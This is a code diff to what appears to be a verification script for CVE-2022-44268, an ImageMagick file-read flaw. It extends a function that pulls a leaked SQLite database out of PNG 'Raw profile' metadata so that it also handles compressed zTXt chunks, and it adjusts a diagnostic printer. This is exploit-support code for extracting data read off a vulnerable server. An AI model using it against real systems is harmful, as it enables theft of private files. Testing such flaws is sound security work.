@@ -72,24 +72,27 @@ def recover_profile(png_data: bytes) -> bytes:
         kind = png_data[offset + 4:offset + 8]
         payload = png_data[offset + 8:offset + 8 + size]
         offset += size + 12
-        if kind != b"tEXt" or bytes([0]) not in payload:
+        if kind not in (b"tEXt", b"zTXt") or bytes([0]) not in payload:
             continue
         keyword, value = payload.split(bytes([0]), 1)
         if not keyword.lower().startswith(b"raw profile type"):
             continue
         try:
+            if kind == b"zTXt":
+                if len(value) < 2 or value[0] != 0:
+                    continue
+                value = zlib.decompress(value[1:])
             lines = value.decode("latin-1").splitlines()
             if len(lines) < 4:
                 continue
-            # ImageMagick's Raw profile tEXt value is:
+            # ImageMagick's Raw profile payload is:
             # blank line, profile name, decimal byte length, then hex data.
             raw = bytes.fromhex("".join(lines[3:]))
             if raw.startswith(b"SQLite format 3" + bytes([0])):
                 return raw
-        except ValueError:
+        except (ValueError, zlib.error):
             continue
-    raise AssertionError("CVE-2022-44268 did not return the requested SQLite file in Raw profile tEXt metadata")
-
+    raise AssertionError("CVE-2022-44268 did not return the requested SQLite file in Raw profile metadata")
 
 def describe_png_chunks(png_data: bytes) -> None:
     """Print metadata structure only; never print recovered file contents."""
@@ -101,13 +104,18 @@ def describe_png_chunks(png_data: bytes) -> None:
         payload = png_data[offset + 8:offset + 8 + size]
         offset += size + 12
         summary.append((kind.decode("ascii", "replace"), size))
-        if kind == b"tEXt" and bytes([0]) in payload:
+        if kind in (b"tEXt", b"zTXt") and bytes([0]) in payload:
             keyword, value = payload.split(bytes([0]), 1)
             if keyword.lower().startswith(b"raw profile type"):
-                lines = value.decode("latin-1").splitlines()
-                print("[diagnostic] Raw profile key:", keyword.decode("latin-1", "replace"))
-                print("[diagnostic] Raw profile header:", repr(lines[:3]))
-                print("[diagnostic] Raw profile hex character count:", sum(len(line.strip()) for line in lines[3:]))
+                try:
+                    if kind == b"zTXt" and len(value) >= 2 and value[0] == 0:
+                        value = zlib.decompress(value[1:])
+                    lines = value.decode("latin-1").splitlines()
+                    print("[diagnostic] Raw profile chunk type/key:", kind.decode(), keyword.decode("latin-1", "replace"))
+                    print("[diagnostic] Raw profile header:", repr(lines[:3]))
+                    print("[diagnostic] Raw profile hex character count:", sum(len(line.strip()) for line in lines[3:]))
+                except (ValueError, zlib.error):
+                    print("[diagnostic] Raw profile metadata could not be decoded")
         if kind == b"IEND":
             break
     print("[diagnostic] PNG chunk summary:", summary)
